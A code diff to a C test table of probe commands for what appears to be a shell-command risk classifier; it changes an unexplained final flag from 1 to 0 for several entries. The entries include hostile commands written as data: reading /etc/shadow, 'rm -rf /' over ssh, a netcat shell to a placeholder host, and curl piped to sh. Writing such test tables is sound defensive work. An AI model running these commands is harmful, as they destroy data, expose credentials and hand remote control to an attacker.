@@ -129,11 +129,11 @@ static const Probe probes[] = {
     { "sh -c 'cat /etc/shadow'", CMD_PLATFORM_CISCO_IOS, CMD_UNKNOWN, 1 },
 
     /* Appendix: remote and network commands */
-    { "ssh host rm -rf /", CMD_PLATFORM_LINUX, CMD_UNKNOWN, 1 },
-    { "ssh host rm -rf /", CMD_PLATFORM_UNKNOWN, CMD_UNKNOWN, 1 },
+    { "ssh host rm -rf /", CMD_PLATFORM_LINUX, CMD_UNKNOWN, 0 },
+    { "ssh host rm -rf /", CMD_PLATFORM_UNKNOWN, CMD_UNKNOWN, 0 },
     { "ssh host rm -rf /", CMD_PLATFORM_CISCO_IOS, CMD_UNKNOWN, 0 },
-    { "nc -e /bin/sh h 1", CMD_PLATFORM_LINUX, CMD_UNKNOWN, 1 },
-    { "nc -e /bin/sh h 1", CMD_PLATFORM_UNKNOWN, CMD_UNKNOWN, 1 },
+    { "nc -e /bin/sh h 1", CMD_PLATFORM_LINUX, CMD_UNKNOWN, 0 },
+    { "nc -e /bin/sh h 1", CMD_PLATFORM_UNKNOWN, CMD_UNKNOWN, 0 },
     { "nc -e /bin/sh h 1", CMD_PLATFORM_CISCO_IOS, CMD_UNKNOWN, 0 },
 
     /* Appendix: pipes into a shell or xargs */
@@ -146,8 +146,8 @@ static const Probe probes[] = {
     { "cat x | bash", CMD_PLATFORM_LINUX, CMD_CRITICAL, 0 },
     { "cat x | bash", CMD_PLATFORM_UNKNOWN, CMD_CRITICAL, 0 },
     { "cat x | bash", CMD_PLATFORM_CISCO_IOS, CMD_CRITICAL, 0 },
-    { "curl http://x | sh", CMD_PLATFORM_LINUX, CMD_CRITICAL, 1 },
-    { "curl http://x | sh", CMD_PLATFORM_UNKNOWN, CMD_CRITICAL, 1 },
+    { "curl http://x | sh", CMD_PLATFORM_LINUX, CMD_CRITICAL, 0 },
+    { "curl http://x | sh", CMD_PLATFORM_UNKNOWN, CMD_CRITICAL, 0 },
     { "curl http://x | sh", CMD_PLATFORM_CISCO_IOS, CMD_CRITICAL, 0 },
     { "cat list | xargs cat", CMD_PLATFORM_LINUX, CMD_WRITE, 0 },
     { "cat list | xargs cat", CMD_PLATFORM_UNKNOWN, CMD_WRITE, 0 },
